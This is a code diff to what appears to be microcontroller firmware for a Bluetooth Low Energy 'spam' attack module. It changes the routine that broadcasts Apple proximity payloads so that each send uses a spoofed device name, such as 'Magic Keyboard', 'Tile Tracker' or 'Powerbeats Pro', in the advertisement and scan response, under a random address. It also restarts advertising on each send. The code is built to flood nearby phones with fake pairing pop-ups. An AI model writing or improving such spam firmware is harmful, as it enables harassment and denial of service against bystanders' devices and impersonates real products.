@@ -261,13 +261,20 @@ void sendApplePayload() {
   int idx = random(apple_payload_count);
   BLEAdvertisementData advData;
   advData.setFlags(0x06);
+  advData.setName(getRandomBLEName());  
   advData.addData(std::string((char*)apple_payloads[idx].data, apple_payloads[idx].len));
 
   if (!pAdvertising) return;
+
+  BLEAdvertisementData scanResp;
+  scanResp.setName(getRandomBLEName());
+
+  pAdvertising->stop();
   pAdvertising->setDeviceAddress(dummy_addr, BLE_ADDR_TYPE_RANDOM);
   pAdvertising->setAdvertisementData(advData);
+  pAdvertising->setScanResponseData(scanResp);
+  pAdvertising->start();
   Serial.printf("sendApplePayload passed through\n");
-  // no start()/stop() — advertising is already running
 }
 
 const char* getRandomBLEName() {
@@ -287,7 +294,8 @@ const char* getRandomBLEName() {
     "Magic Keyboard",
     "Tile Tracker",
     "SmartTag",
-    "Powerbeats Pro"
+    "Powerbeats Pro",
+    "WTF IS THIS?",
   };
   const int count = sizeof(names) / sizeof(names[0]);
   return names[random(count)];
@@ -680,10 +688,6 @@ void loop() {
 
     if (settledMode == BLE_SPAM_MODULE) {
       deinitBLESpam();
-    }
-
-    if (current_Mode == BLE_SPAM_MODULE) {
-      //initBLESpam();
     }
 
     // Reconfigure radios for the new mode
